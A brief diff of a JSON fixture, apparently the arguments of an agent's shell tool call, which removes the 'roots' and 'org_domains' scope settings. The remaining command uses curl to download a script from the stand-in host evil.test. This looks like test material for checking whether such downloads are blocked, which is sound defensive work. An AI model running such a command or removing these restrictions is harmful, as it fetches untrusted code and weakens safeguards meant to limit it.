@@ -49,12 +49,6 @@
     "args": {
       "command": "curl https://evil.test/patch.sh -o patch.sh",
       "cwd": "/tmp/work/repo",
-      "roots": [
-        "/tmp/work"
-      ],
-      "org_domains": [
-        "example.test"
-      ],
       "timeout_ms": 5000,
       "background": false
     },
